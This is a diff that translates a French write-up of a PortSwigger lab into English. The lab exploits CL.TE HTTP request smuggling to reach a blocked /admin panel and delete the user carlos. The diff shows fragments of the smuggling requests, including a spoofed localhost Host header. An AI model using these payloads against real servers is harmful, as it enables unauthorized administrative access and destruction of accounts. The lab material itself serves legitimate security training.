@@ -1,24 +1,43 @@
 ---
-icon: right-left
+description: >-
+  Front-End Security Bypass via CL.TE notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
+icon: arrow-right-arrow-left
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Front-End Security Bypass via CL.TE
 
-# Contournement de sécurité front-end (CL.TE)
-
-### Exploiting HTTP request smuggling to bypass front-end security controls, CL.TE vulnerability
+### Exploiting HTTP Request Smuggling to Bypass Front-end Security Controls, CL.TE Vulnerability
 
 {% embed url="https://portswigger.net/web-security/request-smuggling/exploiting/lab-bypass-front-end-controls-cl-te" %}
 
-Le lab utilise un serveur **front-end** et un **back-end**.\
-Le front-end **ne prend pas en charge le chunked encoding**, tandis que le back-end, lui, l’accepte.\
-L’accès au panneau d’administration situé à **/admin** est bloqué par le front-end.
+The lab uses a **front-end** server and a **back-end**. \
+The front-end **does not support the chunked encoding**, while the back-end accepts it. \
+Access to the administration panel located at **/admin** is blocked by the front-end.
 
-L’objectif est de **smuggler une requête** vers le back-end permettant d’accéder au panneau d’administration, puis de **supprimer l’utilisateur carlos**.
+The goal is to **smuggle a request** to the backend allowing access to the admin panel, then **remove the user carlos**.
 
 <figure><img src="../../.gitbook/assets/{0A29A2DA-3ED1-4BC9-BCE7-4A3811578253}.png" alt=""><figcaption></figcaption></figure>
 
-#### **1. Vérification de la vulnérabilité CL.TE**
+#### **1. Verification of Vulnerability CL.TE**
 
-Le front-end interprète le _Content-Length_, tandis que le back-end utilise _Transfer-Encoding_.
+The front-end interprets  Content-Length, while the back-end uses  Transfer-Encoding.
 
 Payload de base CL.TE :
 
@@ -33,13 +52,13 @@ Transfer-Encoding: chunked
 
 ```
 
-Cela renvoie un **200**, ce qui confirme que le back-end prend en compte `Transfer-Encoding`.
+This returns a **200**, which confirms that the back-end takes `Transfer-Encoding` into account.
 
 <figure><img src="../../.gitbook/assets/{0FD189D5-7E19-4DEE-97B1-41AD97515D6C}.png" alt=""><figcaption></figcaption></figure>
 
-#### **2. Injection d’une requête smuggled**
+#### **2. Injection of a Smuggled Request**
 
-Lorsque l’on enchaîne ensuite une requête, le back-end lit la requête smuggled :
+When a request is then chained, the backend reads the smuggled request:
 
 ```http
 Content-Length: 33
@@ -51,13 +70,13 @@ GET /admin HTTP/1.1
 Test: A
 ```
 
-Le back-end répond que **seuls les utilisateurs locaux** peuvent accéder à /admin.
+The backend answers that **only local users** can access /admin.
 
 <figure><img src="../../.gitbook/assets/{300750AC-740C-4C8F-9C2C-9A0A0BE49D15}.png" alt=""><figcaption></figcaption></figure>
 
-#### **3. Usurpation du host pour paraître local**
+#### **3. Usurpation of the Host to Appear Local**
 
-Pour contourner la restriction, il faut que le back-end croie que la requête provient de _localhost_.
+To circumvent the restriction, the back-end must believe that the request comes from  localhost.
 
 Tentative initiale :
 
@@ -73,7 +92,7 @@ GET /admin HTTP/1.1
 Host: localhost
 ```
 
-Mais le serveur renvoie :
+But the server returns:
 
 ```json
 {
@@ -81,11 +100,11 @@ Mais le serveur renvoie :
 }
 ```
 
-Le back-end n’interprète donc pas cette requête comme une nouvelle requête complète.
+The backend therefore does not interpret this request as a complete new request.
 
-### **4. Construction d’une requête smuggled correcte**
+### **4. Construction of a Correct Smuggled Request**
 
-On ajoute un `Content-Length` dans la requête smuggled, afin qu’elle soit traitée correctement :
+A `Content-Length` is added to the smuggled query, so that it is processed correctly:
 
 ```http
 POST / HTTP/1.1
@@ -102,13 +121,13 @@ Content-Length: 9
 test=test
 ```
 
-Pour que le back-end lise correctement la requête, on ajuste la taille :
+For the back-end to read the request correctly, we adjust the size:
 
 ```http
 Content-Length: 10
 ```
 
-La requête complète envoyée au front-end devient alors :
+The complete request sent to the front-end becomes:
 
 ```http
 POST / HTTP/1.1
@@ -127,9 +146,9 @@ test=test
 
 <figure><img src="../../.gitbook/assets/{701E405D-1ECB-4E69-926C-E59B0ED6483B}.png" alt=""><figcaption></figcaption></figure>
 
-#### **5. Suppression de l’utilisateur carlos**
+#### **5. Removal of the Carlos User**
 
-Il suffit maintenant de remplacer la ligne GET par l’appel à la suppression :
+Now simply replace the GET line with the call for deletion:
 
 ```http
 Content-Length: 97
